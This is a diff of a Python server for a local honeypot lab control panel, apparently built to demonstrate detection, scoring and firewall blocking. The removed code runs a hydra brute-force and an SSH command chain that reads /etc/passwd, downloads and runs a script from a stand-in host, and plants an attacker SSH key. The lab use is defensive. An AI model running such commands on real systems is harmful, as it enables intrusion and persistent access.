@@ -1,209 +1,176 @@
 #!/usr/bin/env python3
-"""Honeycomb control panel: a web page whose buttons drive the real pipeline.
-
-    python scripts/demo_gui.py            # serves http://127.0.0.1:8088
-    HONEYPOT_IP=100.110.169.1 python scripts/demo_gui.py
-
-The page (scripts/demo_gui.html) shows the score, decision, MITRE techniques and
-block status; this server answers its buttons by running the SAME commands you
-would type (honeycomb run / approve / verify / report, and a real hydra+ssh
-attack). The page and the Streamlit dashboard read the same database, so the
-dashboard updates after each action.
-
-Prepare once (needs sudo): sudo scripts/setup_block_rule.sh
-"""
-import collections
-import json
-import os
-import sqlite3
-import subprocess
-import sys
-import threading
+"""Honeycomb control panel server (local). 127.0.0.1 only; lab attacker IP only."""
+import json, os, re, subprocess, sys, threading
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
+IP = "10.77.0.2"
 HERE = os.path.dirname(os.path.abspath(__file__))
-ROOT = os.path.abspath(os.path.join(HERE, ".."))
-sys.path.insert(0, ROOT)
-os.chdir(ROOT)  # config/scoring.yaml, data/, reports/ are relative to the repo
-
-IP = os.environ.get("HONEYPOT_IP", "100.110.169.1")
-PORT = int(os.environ.get("HONEYPOT_PORT", "2222"))
-OPEN_PORT = int(os.environ.get("HONEYPOT_OPEN_PORT", "2223"))
-DB = os.environ.get("HONEYCOMB_DB", "data/honeycomb.db")
-RAW = "data/raw/cowrie.json"
-CONTAINER = os.environ.get("COWRIE_CONTAINER", "honeycomb-cowrie")
-ANALYST = os.environ.get("HONEYCOMB_ANALYST", "Honeycomb Team")
-DASHBOARD_URL = os.environ.get("DASHBOARD_URL", "http://localhost:8501")
-BIND = os.environ.get("PANEL_BIND", "127.0.0.1")
-BIND_PORT = int(os.environ.get("PANEL_PORT", "8088"))
-LOCK = threading.Lock()   # one pipeline/attack at a time
+ROOT = os.path.dirname(HERE)
+PY = sys.executable
+ATK = os.path.expanduser("~/backup/lab_attack_2222.sh")
+ATK_OPEN = os.path.expanduser("~/backup/lab_attack.sh")
+LOG = "cowrie-lab:/cowrie/cowrie-git/var/log/cowrie/cowrie.json"
+SCORE = (f"docker cp {LOG} /tmp/gui_lab.json >/dev/null && rm -f /tmp/gui.db && "
+         f"{PY} -m honeycomb --input /tmp/gui_lab.json --db /tmp/gui.db --no-enrich run")
+LOCK = threading.Lock()
+LABELS = {"login_success": "Login succeeded", "recon_commands": "Reconnaissance commands",
+          "file_download": "File download", "persistence_attempt": "Persistence attempt",
+          "login_brute_force": "Brute-force login", "bad_ip_reputation": "Bad IP reputation",
+          "malicious_file_hash": "Malicious file hash", "campaign_member": "Campaign member"}
 
 
-def _run(cmd, timeout):
+def sh(cmd, limit):
     try:
-        p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
-        return (p.stdout or "") + (p.stderr or ""), p.returncode
-    except subprocess.TimeoutExpired as e:
-        return (e.stdout or "") + (e.stderr or "") + "\n[timed out]", 124
-    except OSError as e:
-        return f"[could not run {cmd[0]}: {e}]", 127
+        p = subprocess.run(cmd, cwd=ROOT, capture_output=True, text=True, timeout=limit)
+        return p.returncode, p.stdout + p.stderr
+    except subprocess.TimeoutExpired:
+        return 124, ""
 
 
-def pull_log():
-    os.makedirs("data/raw", exist_ok=True)
-    py = ("import sys;sys.stdout.write(open('/cowrie/cowrie-git/var/log/cowrie/cowrie.json').read())")
-    out, rc = _run(["docker", "exec", CONTAINER, "python", "-c", py], 30)
-    if rc == 0 and out:
-        with open(RAW, "w") as f:
-            f.write(out)
-    return rc == 0
+def seconds_left(text):
+    units = {"d": 86400, "h": 3600, "m": 60, "s": 1}
+    return sum(int(n) * units[u] for n, u in re.findall(r"(\d+)\s*([dhms])", text or ""))
 
 
-# ---- the actions -----------------------------------------------------------
-def do_attack(port):
-    pw = "/tmp/hc_pw.txt"
-    with open(pw, "w") as f:
-        f.write("123456\npassword\nqwerty\nletmein\nadmin\ntoor\n12345678\nabc123\n")
-    out, _ = _run(["hydra", "-l", "admin", "-P", pw, "-s", str(port),
-                   "ssh://%s" % IP, "-t", "4", "-W", "2"], 90)
-    cmds = ("uname -a; cat /etc/passwd; wget http://198.51.100.9/update.sh; "
-            "chmod +x update.sh; ./update.sh; "
-            "echo 'ssh-rsa AAAAB3Nz attacker@vm' >> ~/.ssh/authorized_keys")
-    sout, _ = _run(["sshpass", "-p", "s3cr3t", "ssh", "-p", str(port),
-                    "-o", "StrictHostKeyChecking=no", "-o", "UserKnownHostsFile=/dev/null",
-                    "-o", "ConnectTimeout=8", "root@%s" % IP, cmds], 45)
-    text = out + "\n" + sout
-    blocked = "timed out" in text.lower() or "connection refused" in text.lower()
-    return {"tone": "ok" if blocked else "warn",
-            "summary": ("Blocked: the attacker could not reach port %d" % port) if blocked
-                       else "Attacker got in on port %d and ran commands" % port,
-            "command": "hydra -l admin -P pw.txt ssh://%s:%d  +  ssh root@%s" % (IP, port, IP),
-            "output": text.strip()}
+def state():
+    _, out = sh([PY, "-m", "honeycomb", "verify", IP], 30)
+    m = re.search(r"(NOT BLOCKED|BLOCKED)(?:\s+packets=(\d+) bytes=(\d+)\s+expires in (.+))?", out)
+    if not m:
+        return {"known": False, "blocked": False, "drops": 0, "expires_in": 0, "raw": out.strip()}
+    return {"known": True, "blocked": m.group(1) == "BLOCKED", "drops": int(m.group(2) or 0),
+            "expires_in": seconds_left(m.group(4)), "raw": out.strip()}
 
 
-def do_analyze():
-    pull_log()
-    from honeycomb.src.pipeline import run_pipeline
-    from honeycomb.src.behavior import detect_behaviors
-    results = run_pipeline(RAW, DB, enrich=False, out=lambda *a: None)
-    res = next((r for r in results if r["ip"] == IP), None)
-    techs = {}
-    conn = sqlite3.connect(DB)
-    conn.row_factory = sqlite3.Row
-    rows = conn.execute("SELECT * FROM events WHERE src_ip=? AND session_id IS NOT NULL "
-                        "ORDER BY ts_utc", (IP,)).fetchall()
-    conn.close()
-    sess = collections.defaultdict(list)
-    for r in rows:
-        sess[r["session_id"]].append(dict(r))
-    for sid, evs in sess.items():
-        for h in detect_behaviors(evs, sid):
-            techs[h["technique_id"]] = h["behavior"]
-    mitre = [[t, techs[t].replace("_", " ").title()] for t in sorted(techs)]
-    evidence = []
-    for e in (res["evidence"] if res else []):
-        name = e["reason"].split(":")[0].strip()
-        rules = []
-        if "behaviors" in e["reason"]:
-            rules = [x.strip() for x in e["reason"].split("behaviors", 1)[1].split(",") if x.strip()]
-        evidence.append({"name": name, "points": e["points"], "rules": rules})
-    score = res["score"] if res else 0
-    decision = res["action"] if res else "LOG"
-    lines = "\n".join("  +%-3d %-20s [%s]" % (e["points"], e["name"], ", ".join(e["rules"]))
-                      for e in evidence)
-    return {"tone": "info",
-            "summary": "Scored %d - %s" % (score, decision),
-            "command": "python -m honeycomb run --input %s --db %s --no-enrich" % (RAW, DB),
-            "output": "%s\nscore: %d / 100   decision: %s" % (lines, score, decision),
-            "analysis": {"score": score, "decision": decision, "evidence": evidence, "mitre": mitre}}
+def res(tone, summary, command, output, **extra):
+    d = {"tone": tone, "summary": summary, "command": command, "output": output}
+    d.update(extra)
+    return d
 
 
-def do_block():
-    from honeycomb.src.decisions import approve, ApproveRefused
-    try:
-        d = approve(DB, IP, ANALYST, "live brute-force, file download and persistence",
-                    enrich=False)
-    except ApproveRefused as e:
-        return {"tone": "bad", "summary": str(e), "command": "python -m honeycomb approve",
-                "output": str(e)}
-    ok = d["block_result"] == "blocked"
-    return {"tone": "ok" if ok else "warn",
-            "summary": "Approved by %s - %s %s" % (ANALYST, IP, d["block_result"]),
-            "command": 'python -m honeycomb approve %s --by "%s" --reason "..."' % (IP, ANALYST),
-            "output": "APPROVED %s  score=%s  by=%s\nblock: %s" % (
-                IP, d["score"], d["approved_by"], d["block_result"]),
-            "analysis": {"score": d["score"], "decision": "BLOCK_CANDIDATE",
-                         "who": d["approved_by"], "when": d["decided_at"]}}
+def tail(text):
+    return re.sub(r"\n{3,}", "\n\n", text.replace("\r", "")).strip()[-1500:]
 
 
-def do_verify():
-    from honeycomb.src.blocking import verify_ip, BlockingError
-    try:
-        v = verify_ip(IP)
-    except (BlockingError, ValueError) as e:
-        return {"tone": "bad", "summary": "Could not verify: %s" % e,
-                "command": "python -m honeycomb verify %s" % IP, "output": str(e)}
-    if not v["blocked"]:
-        return {"tone": "bad", "summary": "%s is NOT blocked" % IP,
-                "command": "python -m honeycomb verify %s" % IP, "output": "NOT BLOCKED %s" % IP}
-    return {"tone": "ok",
-            "summary": "Blocked - %d packets dropped" % v["packets"],
-            "command": "python -m honeycomb verify %s" % IP,
-            "output": "%s  BLOCKED  packets=%d bytes=%d  expires_in=%ss" % (
-                IP, v["packets"], v["bytes"], v["expires_in"])}
+def attack(script, port):
+    cmd = "bash " + script.replace(os.path.expanduser("~"), "~")
+    was_blocked = state().get("blocked", False)
+    limit = 30 if was_blocked else 80
+    out_file = "/tmp/gui_attack.out"
+    timed_out = False
+    with open(out_file, "w") as f:
+        p = subprocess.Popen(["bash", script], cwd=ROOT, stdout=f, stderr=subprocess.STDOUT)
+        try:
+            p.wait(timeout=limit)
+        except subprocess.TimeoutExpired:
+            p.kill()
+            timed_out = True
+    with open(out_file, errors="replace") as f:
+        out = f.read()
+    if "svr04" in out:
+        if port == 2223:
+            return res("info", "Attacker reached the open trap on port 2223 and was recorded", cmd, tail(out))
+        return res("warn", "Attacker got in on port 2222", cmd, tail(out))
+    if timed_out and was_blocked:
+        return res("ok", "BLOCKED: attacker could not reach port 2222 (connection dropped)", cmd,
+                   "Timed out while 10.77.0.2 was on the block list.\n[check] block list had the IP at attack time: yes")
+    note = "Timed out but the IP is NOT blocked, so this is not a block.\n" if timed_out else ""
+    return res("bad", "Attack script error", cmd, note + tail(out))
 
 
-def do_unblock():
-    from honeycomb.src.blocking import unblock_ip, BlockingError
-    try:
-        unblock_ip(IP)
-    except (BlockingError, ValueError) as e:
-        return {"tone": "bad", "summary": "Unblock failed: %s" % e,
-                "command": "python -m honeycomb ... unblock", "output": str(e)}
-    return {"tone": "ok", "summary": "Rolled back - %s can reach the honeypot again" % IP,
-            "command": "block_ip.sh unblock %s" % IP, "output": "removed %s from the block list" % IP}
+def analyze():
+    _, out = sh(["bash", "-c", SCORE], 60)
+    found, cur = {}, None
+    for line in out.splitlines():
+        m = re.match(r"\s+(\d+\.\d+\.\d+\.\d+)\s+(\d+)\s+(\S+)", line)
+        if m:
+            cur = m.group(1)
+            found[cur] = {"score": int(m.group(2)), "decision": m.group(3), "evidence": []}
+            continue
+        m = re.match(r"\s+\+(\d+)\s+(\w+): behaviors (.*)", line)
+        if m and cur:
+            name = m.group(2)
+            found[cur]["evidence"].append({"name": name, "label": LABELS.get(name, name),
+                                           "points": int(m.group(1)),
+                                           "rules": [r.strip() for r in m.group(3).split(",")]})
+    info = found.get(IP) or (next(iter(found.values())) if found else None)
+    cmd = "docker cp trap log, then python -m honeycomb run"
+    if not info:
+        return res("bad", "No score produced", cmd, tail(out))
+    keep = [l for l in out.splitlines() if not l.startswith(("[9]", "[10]"))]
+    return res("info", f"Score {info['score']}: {info['decision']}", cmd, tail("\n".join(keep)), analysis=info)
 
 
-def do_report():
-    from honeycomb.src.report import build_report
-    try:
-        md = build_report(DB, IP, enrich=False)
-    except KeyError as e:
-        return {"tone": "warn", "summary": str(e.args[0]),
-                "command": "python -m honeycomb report %s" % IP, "output": str(e.args[0])}
-    os.makedirs("reports", exist_ok=True)
-    path = os.path.join("reports", "%s.md" % IP)
-    with open(path, "w") as f:
-        f.write(md)
-    return {"tone": "info", "summary": "Incident report written to %s" % path,
-            "command": "python -m honeycomb report %s --output %s" % (IP, path),
-            "output": md[:1800]}
+def toggle(fn, ok_text, cmd):
+    code = f"from honeycomb.src.blocking import {fn}; print({fn}('{IP}'))"
+    _, out = sh([PY, "-c", code], 30)
+    if out.strip().endswith("True"):
+        return res("ok", ok_text, cmd, out.strip())
+    return res("bad", f"{fn} failed", cmd, out.strip())
 
 
-def do_status():
-    from honeycomb.src.blocking import verify_ip, BlockingError
-    try:
-        v = verify_ip(IP)
-        return {"blocked": v["blocked"], "drops": v["packets"],
-                "expires_in": v["expires_in"], "known": True}
-    except (BlockingError, ValueError):
-        return {"blocked": False, "drops": 0, "expires_in": None, "known": False}
+def block():
+    return toggle("block_ip", "Blocked 10.77.0.2 on port 2222 (port 2223 stays open)",
+                  f"ssh -i ~/.ssh/honeycomb_blocker honeycomb-blocker@127.0.0.1 block {IP}")
 
 
-ACTIONS = {"attack2222": lambda: do_attack(PORT), "attack2223": lambda: do_attack(OPEN_PORT),
-           "analyze": do_analyze, "block": do_block, "verify": do_verify,
-           "unblock": do_unblock, "report": do_report}
+def unblock():
+    return toggle("unblock_ip", "Unblocked 10.77.0.2 on port 2222",
+                  f"ssh -i ~/.ssh/honeycomb_blocker honeycomb-blocker@127.0.0.1 unblock {IP}")
 
 
-def page():
-    with open(os.path.join(HERE, "demo_gui.html"), encoding="utf-8") as f:
-        html = f.read()
-    return html.replace("__DASHBOARD_URL__", DASHBOARD_URL).replace("100.110.169.1", IP)
+def verify():
+    st = state()
+    cmd = f"python -m honeycomb verify {IP}"
+    if not st["known"]:
+        return res("bad", "Cannot read the firewall", cmd, st["raw"])
+    if not st["blocked"]:
+        return res("bad", "NOT BLOCKED: 10.77.0.2 is not in the block list", cmd, st["raw"])
+    if st["drops"] == 0:
+        return res("ok", "BLOCKED, no attack attempted yet (0 packets)", cmd, st["raw"])
+    return res("ok", f"BLOCKED, {st['drops']} packets dropped", cmd, st["raw"])
+
+
+ACTIONS = {"attack2222": lambda: attack(ATK, 2222), "attack2223": lambda: attack(ATK_OPEN, 2223),
+           "analyze": analyze, "block": block, "unblock": unblock, "verify": verify}
+
+# --- Wazuh: write every defender action as one JSON line ---
+import os as _os, json as _json, datetime as _dt
+RESP_LOG = _os.path.expanduser("~/honeycomb-test/data/raw/honeycomb_response.json")
+_last = {"score": "not analyzed"}
+
+def _log_response(action, result):
+    if not isinstance(result, dict) or result.get("tone") == "bad":
+        return
+    st = state()
+    line = {"honeycomb": "response", "hc_action": action, "ip": IP, "port": "2222",
+            "score": _last["score"], "drops": st.get("drops", 0),
+            "summary": result.get("summary", ""), "source": "control_panel",
+            "timestamp": _dt.datetime.now(_dt.timezone.utc).isoformat()}
+    with open(RESP_LOG, "a") as f:
+        f.write(_json.dumps(line) + "\n")
+
+def _wrap(name, fn):
+    def inner(*a, **k):
+        r = fn(*a, **k)
+        try:
+            if name == "analyze":
+                sc = (r.get("analysis") or {}).get("score", r.get("score"))
+                if sc is not None: _last["score"] = sc
+            else:
+                _log_response(name, r)
+        except Exception as e:
+            print("wazuh log skipped:", e)
+        return r
+    return inner
+
+for _n in ("analyze", "block", "unblock", "verify"):
+    ACTIONS[_n] = _wrap(_n, ACTIONS[_n])
+
 
 
 class Handler(BaseHTTPRequestHandler):
-    def _send(self, code, body, ctype="application/json"):
-        data = body.encode("utf-8") if isinstance(body, str) else body
+    def _send(self, code, body, ctype):
+        data = body.encode()
         self.send_response(code)
         self.send_header("Content-Type", ctype)
         self.send_header("Content-Length", str(len(data)))
@@ -211,45 +178,32 @@ class Handler(BaseHTTPRequestHandler):
         self.wfile.write(data)
 
     def do_GET(self):
-        if self.path.split("?")[0] in ("/", "/index.html"):
-            return self._send(200, page(), "text/html; charset=utf-8")
-        if self.path.startswith("/api/status"):
-            return self._send(200, json.dumps(do_status()))
-        self._send(404, json.dumps({"error": "not found"}))
+        path = self.path.split("?")[0]
+        if path == "/":
+            with open(os.path.join(HERE, "demo_gui.html"), encoding="utf-8") as f:
+                self._send(200, f.read(), "text/html; charset=utf-8")
+        elif path == "/api/status":
+            self._send(200, json.dumps(state()), "application/json")
+        else:
+            self._send(404, "not found", "text/plain")
 
     def do_POST(self):
-        name = self.path.strip("/").split("/")[-1]
-        fn = ACTIONS.get(name)
-        if not fn:
-            return self._send(404, json.dumps({"error": "unknown action %r" % name}))
-        try:
-            length = int(self.headers.get("Content-Length") or 0)
-            if length:
-                self.rfile.read(length)
-        except (TypeError, ValueError):
-            pass
+        origin = self.headers.get("Origin")
+        if origin and origin != "http://127.0.0.1:8088":
+            self._send(403, "{}", "application/json")
+            return
+        name = self.path.rsplit("/", 1)[-1]
+        if not (self.path.startswith("/api/") and name in ACTIONS):
+            self._send(404, "{}", "application/json")
+            return
         with LOCK:
-            try:
-                result = fn()
-            except Exception as e:  # never 500 the demo; show the error on the page
-                result = {"tone": "bad", "summary": "Action failed: %s" % e,
-                          "command": name, "output": repr(e)}
-        self._send(200, json.dumps(result))
+            result = ACTIONS[name]()
+        self._send(200, json.dumps(result), "application/json")
 
-    def log_message(self, *a):
+    def log_message(self, *args):
         pass
 
 
-def main():
-    httpd = ThreadingHTTPServer((BIND, BIND_PORT), Handler)
-    print("Honeycomb panel on http://%s:%d   (honeypot %s:%d, db %s)" % (
-        BIND, BIND_PORT, IP, PORT, DB))
-    print("Open that URL in the browser. Ctrl+C to stop.")
-    try:
-        httpd.serve_forever()
-    except KeyboardInterrupt:
-        print("\nstopped")
-
-
 if __name__ == "__main__":
-    main()
+    print("Control panel: http://127.0.0.1:8088   (Ctrl+C to stop)")
+    ThreadingHTTPServer(("127.0.0.1", 8088), Handler).serve_forever()
